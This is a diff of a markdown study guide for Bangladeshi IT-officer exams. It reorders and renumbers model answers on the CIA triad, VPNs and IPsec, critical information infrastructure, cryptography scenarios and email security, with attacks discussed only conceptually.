-   *All three are needed together. Data that is perfectly secret but unavailable is useless, and data that is available but has been altered is worse than useless. (Diagram: GeeksforGeeks, "The CIA Triad in Cryptography".)*
-
-   (a) Confidentiality
-   - Prevents unauthorised disclosure of information.
-   - Achieved by: encryption at rest and in transit, strong authentication, role-based access control, least privilege, data classification and labelling, physical security.
-   - Threats: data breach, eavesdropping, phishing, insider disclosure, stolen device.
-   - Banking example: a customer's account balance must be visible only to that customer and authorised staff.
-
-   (b) Integrity
-   - Ensures data is accurate, complete and modified only by authorised parties in authorised ways.
-   - Achieved by: cryptographic hashing, digital signatures, message authentication codes, checksums, database constraints, audit trails, version control, maker-checker approval.
-   - Threats: unauthorised modification, man-in-the-middle tampering, malware corruption, human error.
-   - Banking example: a transfer of 5,000 taka must not become 50,000 taka in transit or in storage.
-
-   (c) Availability
-   - Ensures authorised users can access systems and data whenever required.
-   - Achieved by: redundancy and clustering, load balancing, backups with tested restores, DR site, UPS and generators, DDoS protection, capacity planning, patching.
-   - Threats: DDoS, ransomware, hardware failure, power outage, natural disaster.
-   - Banking example: ATMs and internet banking must work at 2 a.m. on a holiday.
-
-   - Two further principles are often added to the triad: Authenticity (the data really is from who it claims) and Non-repudiation (the sender cannot deny sending it). Together these five are sometimes called the Parkerian or extended model.
-
-4. **Describe how the principles of Confidentiality, Integrity, and Availability work together to protect organizational data, and provide one real-world example of a security breach where one or more of these principles were compromised.** *[Combined Bank Senior Officer (IT) 17.10.2025 compact it 1428 (ET: E-Zone)]*
+5. **Describe how the principles of Confidentiality, Integrity, and Availability work together to protect organizational data, and provide one real-world example of a security breach where one or more of these principles were compromised.** *[Combined Bank Senior Officer (IT) 17.10.2025 compact it 1428 (ET: E-Zone)]*
 
 Answer:
 
@@ -6504,36 +6549,6 @@ Answer:
    ![The CIA triad with confidentiality, integrity and availability as the three sides of information security](images/cia-triad-gfg.webp)
 
    *Take a bank's transaction record. **Confidentiality** keeps the balance visible only to the account holder and authorised staff. **Integrity** guarantees the amount is exactly what was authorised and that no one has altered it. **Availability** means the customer can reach the account at 2 a.m. on a holiday. Lose any one and the other two lose their value. (Diagram: GeeksforGeeks, "The CIA Triad in Cryptography".)*
-
-5. **What is CIA Triad?** *[EGCB Sub-Divisional Engineer (ICT) 28.01.2023 compact it 563 (ET: BUET)], [Teletalk Assistant Manager (IT) 2023 compact it 465 (ET: N/A)]*
-
-Answer: The CIA triad is the core model of information security, consisting of three principles that every security control exists to protect.
-
-   | Principle | Meaning | Achieved by | Violated by |
-   |---|---|---|---|
-   | Confidentiality | Only authorised people can access the data | Encryption, access control, authentication, least privilege | Data breach, eavesdropping, phishing |
-   | Integrity | Data is accurate and unaltered | Hashing, digital signatures, checksums, audit logs | Unauthorised modification, MITM tampering |
-   | Availability | Data and systems are accessible when needed | Redundancy, backups, DR site, DDoS protection | DDoS, ransomware, hardware failure |
-
-   Why the triad matters
-   - It gives a complete framework for assessing security. Every threat can be classified by which leg it attacks, and every control by which leg it protects.
-   - It forces balance. Strengthening one leg often weakens another, so the design must be deliberate rather than accidental.
-
-   Extended model
-   - Two further properties are commonly added: Authenticity (the data genuinely originates from the claimed source) and Non-repudiation (the originator cannot later deny it).
-
-   Mapping attacks to the triad
-
-   | Attack | Principle violated |
-   |---|---|
-   | Eavesdropping, data theft | Confidentiality |
-   | Data tampering, MITM modification | Integrity |
-   | DDoS, ransomware | Availability |
-
-   The triad
-   ![The three principles of the CIA triad — confidentiality, integrity and availability](images/cia-triad-gfg.webp)
-
-   *The CIA triad is the three-part definition of information security: keep data **secret** from those who should not see it, keep it **accurate and unaltered**, and keep it **accessible** to those who should have it. Every control you can name serves one of the three. (Diagram: GeeksforGeeks, "The CIA Triad in Cryptography".)*
 
 6. **Preserving confidentiality integrity and availability of data is a restatement of the concern over falsification, interception, masquerade and denial of service. Explain how the first three concepts relate to the last four.** *[Bangladesh Bank Assistant Programmer 03.02.2023 compact it 435 (ET: BIBM)]*
 
@@ -6570,7 +6585,37 @@ Answer: Each of the four threats attacks one or more of the three principles. Th
 
    *"Preserving confidentiality, integrity and availability of data" is the textbook definition of **computer security** (information security) itself — it is the CIA triad stated in words. (Diagram: GeeksforGeeks, "The CIA Triad in Cryptography".)*
 
-7. **Information System কী? Information Syetem -এর সুরক্ষায় প্রয়োজনীয় পদক্ষেপ সংক্ষেপে বর্ণনা করুন?** *[41th BCS 2021 compact it 883-884 (ET: N/A)]*
+7. **What is CIA Triad?** *[EGCB Sub-Divisional Engineer (ICT) 28.01.2023 compact it 563 (ET: BUET)], [Teletalk Assistant Manager (IT) 2023 compact it 465 (ET: N/A)]*
+
+Answer: The CIA triad is the core model of information security, consisting of three principles that every security control exists to protect.
+
+   | Principle | Meaning | Achieved by | Violated by |
+   |---|---|---|---|
+   | Confidentiality | Only authorised people can access the data | Encryption, access control, authentication, least privilege | Data breach, eavesdropping, phishing |
+   | Integrity | Data is accurate and unaltered | Hashing, digital signatures, checksums, audit logs | Unauthorised modification, MITM tampering |
+   | Availability | Data and systems are accessible when needed | Redundancy, backups, DR site, DDoS protection | DDoS, ransomware, hardware failure |
+
+   Why the triad matters
+   - It gives a complete framework for assessing security. Every threat can be classified by which leg it attacks, and every control by which leg it protects.
+   - It forces balance. Strengthening one leg often weakens another, so the design must be deliberate rather than accidental.
+
+   Extended model
+   - Two further properties are commonly added: Authenticity (the data genuinely originates from the claimed source) and Non-repudiation (the originator cannot later deny it).
+
+   Mapping attacks to the triad
+
+   | Attack | Principle violated |
+   |---|---|
+   | Eavesdropping, data theft | Confidentiality |
+   | Data tampering, MITM modification | Integrity |
+   | DDoS, ransomware | Availability |
+
+   The triad
+   ![The three principles of the CIA triad — confidentiality, integrity and availability](images/cia-triad-gfg.webp)
+
+   *The CIA triad is the three-part definition of information security: keep data **secret** from those who should not see it, keep it **accurate and unaltered**, and keep it **accessible** to those who should have it. Every control you can name serves one of the three. (Diagram: GeeksforGeeks, "The CIA Triad in Cryptography".)*
+
+8. **Information System কী? Information Syetem -এর সুরক্ষায় প্রয়োজনীয় পদক্ষেপ সংক্ষেপে বর্ণনা করুন?** *[41th BCS 2021 compact it 883-884 (ET: N/A)]*
 
 Answer:
 
@@ -6614,7 +6659,7 @@ Answer:
 
    - Guiding principle: defence in depth — technical, physical and administrative layers together, since no single control is sufficient.
 
-8. **What is non-repudiation in network security? Give a proper example.** *[Bangladesh Water Development Board Assistant Programmer 2018 compact it 1189 (ET: N/A)]*
+9. **What is non-repudiation in network security? Give a proper example.** *[Bangladesh Water Development Board Assistant Programmer 2018 compact it 1189 (ET: N/A)]*
 
 Answer: Non-repudiation is the assurance that someone cannot later DENY having sent a message or performed an action. It provides undeniable proof of origin and of delivery.
 
@@ -6640,49 +6685,32 @@ Answer: Non-repudiation is the assurance that someone cannot later DENY having s
    Where non-repudiation sits
    - It is not part of the original CIA triad; it is added in the extended model alongside authenticity. It is the property that makes electronic contracts, e-tendering and digital banking legally workable, and it is why the ICT Act 2006 gives digital signatures legal recognition in Bangladesh.
 
-9. **Person A gives Person B access to an account. Person B discovers a weakness and subsequently sends an unauthorized or malicious request that appears to originate from Person A. Answer the following:** *[BPDB Assistant Engineer (CSE) 09.10.2026 (ET: N/A)]*
-(i) Which property of the CIA triad is violated when an unauthorized person modifies data? (ii) What is the attack called when someone pretends to be another user? (iii) What security mechanism should be used to verify the identity of the person making a request? (iv) What security problem arises when multiple people share the same user account? (v) What measures should an organization implement to prevent this problem and maintain accountability?
-
-   Answer (i): Integrity. Integrity means data may be changed only by an authorized person in an authorized way, so an unauthorized modification breaks it. (Confidentiality = no unauthorized reading, Availability = the service stays usable.)
-
-   Answer (ii): Impersonation, also called a spoofing or masquerade attack. Here the request only looks as if it came from Person A, so it is identity spoofing; when a victim session is abused to send such a request it is called request forgery (CSRF).
-
-   Answer (iii): Authentication - proving that the requester really is who they claim to be.
-   - Multi-factor authentication: password (something you know) + OTP or hardware token (something you have) + biometric (something you are).
-   - Digital signature or certificate on the request, which also gives non-repudiation.
-   - After authentication, authorization (access control) decides what that identity is allowed to do.
-
-   Answer (iv): A shared account destroys accountability. Every action appears under one user ID, so the audit log cannot say who actually did it, non-repudiation is lost, forensic investigation after an incident fails, and access cannot be revoked for one person without disturbing all the others.
-
-   Answer (v): Measures that restore accountability
-   - Give every person a unique user ID and forbid credential sharing in the security policy.
-   - Enforce multi-factor authentication and a strong password policy with periodic change.
-   - Apply role-based access control with least privilege, so an ID holds only the rights its job needs.
-   - Keep tamper-proof audit logs (who, what, when, from where) and review them regularly.
-   - Use privileged access management for admin accounts: check-out, time limit and session recording.
-   - Revoke access on transfer or exit, and run periodic access reviews.
-
 ## VPN & Tunneling Protocols (IPsec, SSL VPN) (7)
 
-1. **What is the purpose of VPN used in computer security?** *[Dhaka Mass Transit Company Limited (DMTCL) Assistant Engineer (ICT) 27.01.2023 compact it 476 (ET: N/A)]*
+### Previous Year Questions (7)
 
-Answer: A VPN (Virtual Private Network) creates an encrypted tunnel across a public network, so that data travels as if it were on a private network.
+1. **Define Virtual Private Network (VPN). Explain how VPN works and distinguish between Site-to-Site VPN and Remote Access VPN with suitable examples in a banking network.** *[Combined Bank Assistant Engineer (IT) 28.11.2026 (ET: CTI)]*
 
-   Purposes in computer security
-   - Confidentiality — all traffic inside the tunnel is encrypted, so an attacker on public Wi-Fi or an ISP cannot read it.
-   - Secure remote access — employees working from home reach internal servers safely, without exposing those servers to the internet.
-   - Connecting branch offices — a site-to-site VPN links two offices over the internet at a fraction of the cost of a leased line.
-   - Authentication — only users with valid credentials or certificates can establish the tunnel.
-   - Integrity — the protocol detects any modification of the data in transit.
-   - Hiding the internal network — internal IP addresses and topology are not exposed.
-   - Anonymity and location masking — the destination sees the VPN server's IP, not the user's.
-   - Bypassing geographic restrictions and censorship.
-   - Protection on untrusted networks — hotel, airport and café Wi-Fi become usable for sensitive work.
+   Answer: A `Virtual Private Network (VPN)` is a technology that creates a secure, encrypted connection ("tunnel") over a public network like the internet. It lets remote users or branch offices safely connect to a private corporate network as if they were physically inside the building.
 
-   Common protocols
-   - IPsec (network layer), SSL/TLS VPN (browser based), OpenVPN, WireGuard, L2TP/IPsec. PPTP is obsolete and insecure.
+   ![Diagram showing a VPN creating an encrypted tunnel through the public internet between a user and a private network](images/vpn-tunnel.webp)
 
-   - Limitation worth noting: a VPN protects the CHANNEL, not the endpoints. An infected laptop connected by VPN brings its malware straight onto the corporate network, which is why endpoint health checking is used alongside.
+   *A VPN builds an encrypted tunnel across the public internet. (Diagram: GeeksforGeeks, "Virtual Private Network".)*
+
+   How a VPN Works
+   - **Authentication:** The user or branch router proves its identity using certificates, passwords, or multi-factor authentication (MFA).
+   - **Encryption & Tunneling:** Before data leaves the device, the VPN wraps and encrypts each packet inside another packet (`tunneling`) using protocols like `IPsec` or `SSL/TLS`. Even if hackers intercept the traffic on the internet, they only see unreadable scrambled data.
+   - **Decryption:** When the packet reaches the bank's VPN gateway, the gateway unwraps and decrypts it and forwards it to the internal server.
+
+   Site-to-Site VPN vs Remote Access VPN
+
+   | Feature | Site-to-Site VPN | Remote Access VPN |
+   |---|---|---|
+   | What it connects | Entire office network to another network | One individual device to the office network |
+   | Endpoint | Routers or firewalls at each office | VPN client app on a laptop/phone to VPN gateway |
+   | User Setup | Transparent; staff need no VPN app | User logs in manually with VPN software |
+   | Main Protocol | Usually `IPsec` | `SSL/TLS` or `IPsec` |
+   | Banking Example | Connecting a rural branch LAN to Head Office Data Center 24/7 | An IT engineer working from home connecting securely to fix a core server |
 
 2. **In which layer IPsec works?** *[BCC Assistant Programmer 11.11.2023 compact it 547 (ET: N/A)]*
 
@@ -6711,7 +6739,27 @@ Answer: IPsec works at the Network layer (Layer 3) of the OSI model, and at the 
 
    *IPsec works at the **network layer (Layer 3)** of the OSI model — it protects IP packets themselves, so every protocol above it is secured without any change to the applications. That is the key difference from SSL/TLS, which sits at the transport/session boundary and must be built into each application. (Diagram: GeeksforGeeks, "IP Security (IPSec)".)*
 
-3. **What is VPN? How it is working.** *[BOF Assistant Programmer 2022 compact it 732 (ET: MIST)]*
+3. **What is the purpose of VPN used in computer security?** *[Dhaka Mass Transit Company Limited (DMTCL) Assistant Engineer (ICT) 27.01.2023 compact it 476 (ET: N/A)]*
+
+Answer: A VPN (Virtual Private Network) creates an encrypted tunnel across a public network, so that data travels as if it were on a private network.
+
+   Purposes in computer security
+   - Confidentiality — all traffic inside the tunnel is encrypted, so an attacker on public Wi-Fi or an ISP cannot read it.
+   - Secure remote access — employees working from home reach internal servers safely, without exposing those servers to the internet.
+   - Connecting branch offices — a site-to-site VPN links two offices over the internet at a fraction of the cost of a leased line.
+   - Authentication — only users with valid credentials or certificates can establish the tunnel.
+   - Integrity — the protocol detects any modification of the data in transit.
+   - Hiding the internal network — internal IP addresses and topology are not exposed.
+   - Anonymity and location masking — the destination sees the VPN server's IP, not the user's.
+   - Bypassing geographic restrictions and censorship.
+   - Protection on untrusted networks — hotel, airport and café Wi-Fi become usable for sensitive work.
+
+   Common protocols
+   - IPsec (network layer), SSL/TLS VPN (browser based), OpenVPN, WireGuard, L2TP/IPsec. PPTP is obsolete and insecure.
+
+   - Limitation worth noting: a VPN protects the CHANNEL, not the endpoints. An infected laptop connected by VPN brings its malware straight onto the corporate network, which is why endpoint health checking is used alongside.
+
+4. **What is VPN? How it is working.** *[BOF Assistant Programmer 2022 compact it 732 (ET: MIST)]*
 
 Answer: A VPN is a technology that creates a secure encrypted tunnel over a public network, allowing private data to travel across the internet as if it were on a private link.
 
@@ -6734,7 +6782,41 @@ Answer: A VPN is a technology that creates a secure encrypted tunnel over a publ
    Benefits
    - Encryption on untrusted networks, secure remote access, low-cost branch connectivity, hidden internal topology, and IP address masking.
 
-4. **(a) How can VPN provide secure communication platform? Explain site-to-site VPN and remote-access VPN using necessary figures.** *[BPSC Sub-Assistant Engineer (Ministry of Agriculture) 2021 compact it 800 (ET: N/A)]*
+5. **What is VPN? Difference between site to site VPN and Remote access VPN.** *[RAKUB Network System Engineer (PO) 10.10.2021 compact it 840 (ET: N/A)]*
+
+Answer:
+
+   (a) VPN
+   - A Virtual Private Network creates an encrypted tunnel across a public network, so private data travels securely as if on a dedicated private link. It provides confidentiality, authentication and integrity.
+
+   (b) Site-to-Site VPN vs Remote-Access VPN
+
+   | Point | Site-to-Site VPN | Remote-Access VPN |
+   |---|---|---|
+   | What it connects | Two complete networks | One user device to a network |
+   | Endpoints | VPN gateway to VPN gateway | VPN client to VPN gateway |
+   | Client software on user devices | Not required | Required (or a browser for SSL VPN) |
+   | Tunnel | Permanently established | Created on demand, per session |
+   | User awareness | Transparent — users do not know it exists | The user actively connects |
+   | Typical protocol | IPsec in tunnel mode | SSL/TLS VPN, or IPsec with a client |
+   | Authentication | Between gateways, using certificates or a pre-shared key | Per user, ideally with MFA |
+   | Number of connections | Few and fixed | Many and variable |
+   | Bandwidth need | High — carries all inter-office traffic | Moderate per user |
+   | Typical use | Head office to branch office | Employee working from home or travelling |
+   | Management | Configured once by network admins | Managed per user account |
+
+   When each is used
+   - Site-to-site — a bank connecting 50 branches to head office. Cheaper than leased lines and requires no configuration on individual PCs.
+   - Remote-access — the same bank's officers connecting from home, or an auditor accessing systems while travelling.
+
+   - Most organisations run both: site-to-site tunnels for permanent branch connectivity, and a remote-access concentrator for mobile staff.
+
+   The tunnel, drawn
+   ![A VPN tunnel carrying encrypted traffic across the public internet between two endpoints, so that the data is unreadable to anyone on the path](images/vpn-tunnel.webp)
+
+   *A **VPN** builds an encrypted tunnel over the public internet, so a remote user or a branch office behaves as if it were on the private network. **Site-to-site** VPN joins two whole networks — a gateway at each end, permanently up, invisible to the individual hosts; it is how a head office connects to its branches. **Remote-access** VPN connects one user's device to the office network, set up on demand by client software and authenticated per user; it is how a staff member works from home. (Diagram: GeeksforGeeks, "Virtual Private Network (VPN)".)*
+
+6. **(a) How can VPN provide secure communication platform? Explain site-to-site VPN and remote-access VPN using necessary figures.** *[BPSC Sub-Assistant Engineer (Ministry of Agriculture) 2021 compact it 800 (ET: N/A)]*
 
 Answer:
 
@@ -6822,41 +6904,7 @@ Answer:
 
    *At the protocol level this is usually **IPsec**: **AH** for authentication and integrity, **ESP** for encryption, **IKE** to negotiate the keys, and a **Security Association** holding the agreed parameters. (Diagram: GeeksforGeeks, "IP Security (IPSec)".)*
 
-5. **What is VPN? Difference between site to site VPN and Remote access VPN.** *[RAKUB Network System Engineer (PO) 10.10.2021 compact it 840 (ET: N/A)]*
-
-Answer:
-
-   (a) VPN
-   - A Virtual Private Network creates an encrypted tunnel across a public network, so private data travels securely as if on a dedicated private link. It provides confidentiality, authentication and integrity.
-
-   (b) Site-to-Site VPN vs Remote-Access VPN
-
-   | Point | Site-to-Site VPN | Remote-Access VPN |
-   |---|---|---|
-   | What it connects | Two complete networks | One user device to a network |
-   | Endpoints | VPN gateway to VPN gateway | VPN client to VPN gateway |
-   | Client software on user devices | Not required | Required (or a browser for SSL VPN) |
-   | Tunnel | Permanently established | Created on demand, per session |
-   | User awareness | Transparent — users do not know it exists | The user actively connects |
-   | Typical protocol | IPsec in tunnel mode | SSL/TLS VPN, or IPsec with a client |
-   | Authentication | Between gateways, using certificates or a pre-shared key | Per user, ideally with MFA |
-   | Number of connections | Few and fixed | Many and variable |
-   | Bandwidth need | High — carries all inter-office traffic | Moderate per user |
-   | Typical use | Head office to branch office | Employee working from home or travelling |
-   | Management | Configured once by network admins | Managed per user account |
-
-   When each is used
-   - Site-to-site — a bank connecting 50 branches to head office. Cheaper than leased lines and requires no configuration on individual PCs.
-   - Remote-access — the same bank's officers connecting from home, or an auditor accessing systems while travelling.
-
-   - Most organisations run both: site-to-site tunnels for permanent branch connectivity, and a remote-access concentrator for mobile staff.
-
-   The tunnel, drawn
-   ![A VPN tunnel carrying encrypted traffic across the public internet between two endpoints, so that the data is unreadable to anyone on the path](images/vpn-tunnel.webp)
-
-   *A **VPN** builds an encrypted tunnel over the public internet, so a remote user or a branch office behaves as if it were on the private network. **Site-to-site** VPN joins two whole networks — a gateway at each end, permanently up, invisible to the individual hosts; it is how a head office connects to its branches. **Remote-access** VPN connects one user's device to the office network, set up on demand by client software and authenticated per user; it is how a staff member works from home. (Diagram: GeeksforGeeks, "Virtual Private Network (VPN)".)*
-
-6. **What is VPN? Why we use it?** *[Sonali Bank Ltd. Officer IT 2021 compact it 909 (ET: N/A)]*
+7. **What is VPN? Why we use it?** *[Sonali Bank Ltd. Officer IT 2021 compact it 909 (ET: N/A)]*
 
 Answer:
 
@@ -6890,33 +6938,11 @@ Answer:
 
    *কারণগুলো — পাবলিক নেটওয়ার্কে (বিশেষত খোলা Wi-Fi-তে) ট্রাফিক এনক্রিপ্ট করে গোপনীয়তা রক্ষা, দূর থেকে অফিসের অভ্যন্তরীণ সার্ভারে নিরাপদে প্রবেশ, শাখা অফিসগুলোকে এক নেটওয়ার্কে যুক্ত করা, প্রকৃত IP ঠিকানা আড়াল করা, এবং ভাড়া করা লিজড লাইনের তুলনায় অনেক কম খরচে ব্যক্তিগত সংযোগ পাওয়া। (Diagram: GeeksforGeeks, "Virtual Private Network (VPN)".)*
 
-7. **Define Virtual Private Network (VPN). Explain how VPN works and distinguish between Site-to-Site VPN and Remote Access VPN with suitable examples in a banking network.** *[Combined Bank Assistant Engineer (IT) 28.11.2026 (ET: CTI)]*
-
-   Answer: A `Virtual Private Network (VPN)` is a technology that creates a secure, encrypted connection ("tunnel") over a public network like the internet. It lets remote users or branch offices safely connect to a private corporate network as if they were physically inside the building.
-
-   ![Diagram showing a VPN creating an encrypted tunnel through the public internet between a user and a private network](images/vpn-tunnel.webp)
-
-   *A VPN builds an encrypted tunnel across the public internet. (Diagram: GeeksforGeeks, "Virtual Private Network".)*
-
-   How a VPN Works
-   - **Authentication:** The user or branch router proves its identity using certificates, passwords, or multi-factor authentication (MFA).
-   - **Encryption & Tunneling:** Before data leaves the device, the VPN wraps and encrypts each packet inside another packet (`tunneling`) using protocols like `IPsec` or `SSL/TLS`. Even if hackers intercept the traffic on the internet, they only see unreadable scrambled data.
-   - **Decryption:** When the packet reaches the bank's VPN gateway, the gateway unwraps and decrypts it and forwards it to the internal server.
-
-   Site-to-Site VPN vs Remote Access VPN
-
-   | Feature | Site-to-Site VPN | Remote Access VPN |
-   |---|---|---|
-   | What it connects | Entire office network to another network | One individual device to the office network |
-   | Endpoint | Routers or firewalls at each office | VPN client app on a laptop/phone to VPN gateway |
-   | User Setup | Transparent; staff need no VPN app | User logs in manually with VPN software |
-   | Main Protocol | Usually `IPsec` | `SSL/TLS` or `IPsec` |
-   | Banking Example | Connecting a rural branch LAN to Head Office Data Center 24/7 | An IT engineer working from home connecting securely to fix a core server |
-
 ## Critical Information Infrastructure (CII) & Cyber Governance (3)
 
-1. **What is CII? How many CII organizations? Name 10 CII organization name.** *[BEPRC Assistant Programmer 08.08.2026 (ET: N/A)]*
+### Previous Year Questions (3)
 
+1. **What is CII? How many CII organizations? Name 10 CII organization name.** *[BEPRC Assistant Programmer 08.08.2026 (ET: N/A)]*
 
 Answer:
 
@@ -6958,7 +6984,6 @@ Answer:
 
 2. **CTC কী? কী কাজে ব্যবহার হয়?** *[Assistant Programmer - Department of Immigration & Passports 15.07.2026 compact it 1464 (ET: N/A)]*
 
-
 Answer: **The abbreviation "CTC" as printed is ambiguous** — it has several established meanings and the question gives no context sentence to settle it. The honest answer states the most probable reading and then lists the alternatives.
 
    Most probable reading in this paper: **Counter Terrorism and Transnational Crime (CTTC)**
@@ -6983,7 +7008,6 @@ Answer: **The abbreviation "CTC" as printed is ambiguous** — it has several es
    - Related Bangladeshi bodies worth naming alongside CTTC: the **Cyber Crime Investigation Division of CID**, the **BGD e-GOV CIRT** (the national computer incident response team), and the **Digital Security Agency** created under the cyber-security legislation.
 
 3. **(c) Briefly write about the cybersecurity laws of Bangladesh.** *[NPCBL Sub Assistant Engineer: Cyber Security Analyst Date: 11 July 2026 (ET: N/A)]*
-
 
 Answer: Bangladesh's cyber law has been rewritten repeatedly, so the **sequence** is what the question is really testing.
 
@@ -7026,6 +7050,8 @@ Answer: Bangladesh's cyber law has been rewritten repeatedly, so the **sequence*
    - *(Position as of 2026.)*
 
 ## Cryptography & Network Security Scenarios (3)
+
+### Previous Year Questions (3)
 
 1. **Cryptography and Network Security Scenario: [BSCCPL AME 21-08-2026 (BUET)] Cox's Bazar wants to send confidential information to Kuakata through an insecure network. Cox's Bazar first generates a hash value using a Hash Function (H). The message, hash value, and routing data are combined and encrypted using Kuakata's Public Key (Ku). The encrypted ciphertext is transmitted through the network. During transmission, an attacker positioned between Cox's Bazar and Kuakata intercepts the encrypted data. The attacker captures the ciphertext and deliberately blocks it so that Kuakata never receives the message. However, the attacker is unable to read or decrypt the original message because Kuakata's Private Key (\text{Ku}^{-1}) is not available to the attacker. Kuakata is expected to decrypt the received ciphertext using its Private Key (\text{Ku}^{-1}) and verify the integrity of the message using the hash value whenever the message is successfully delivered. Questions: (a) Is there any digital signature? (b) Identify attack. (c) How to identify origin of the? (d) How to manage the attack. (e) Does the described communication provide a Digital Signature? Give reasons. If not, explain how Cox's Bazar can add a Digital Signature using Cox's Bazar's Private Key (\text{Kc}^{-1}) and verification using Cox's Bazar's Public Key (\text{Kc}). (f) Which security services are provided by the system among Confidentiality, Integrity, Authentication, Non-repudiation, and Availability? (g) Suggest suitable techniques or mechanisms to protect the communication against the attack identified in question (b). (h) Draw a complete communication diagram showing \text{Message} \to \text{Hash} \to \text{Routing Data} \to \text{Encryption with Ku} \to \text{Attacker} \to \text{Kuakata} \to \text{Decryption with } \text{Ku}^{-1}, and indicate the keys used in each stage.**
 
@@ -7198,6 +7224,8 @@ Answer: The design combines secret sharing / message splitting with multipath ro
 
 ## Email & Messaging Security (Spam, Phishing) (3)
 
+### Previous Year Questions (3)
+
 1. **Unsoliciated email is called?** *[BARI Assistant Maintenance Engineer 10.05.2024 compact it 1462 (ET: N/A)]*
 
 Answer: Unsolicited email is called SPAM (also called junk email or Unsolicited Bulk Email, UBE).
@@ -7280,6 +7308,8 @@ Answer:
    - Regular review of filter effectiveness and false positives.
 
 ## Buffer Overflow & Software Vulnerabilities (1)
+
+### Previous Year Questions (1)
 
 1. **Explain buffer overflow attack with an example.** *[BTCL Assistant Manager (Technical) 2023 compact it 592 (ET: BUET)]*
 
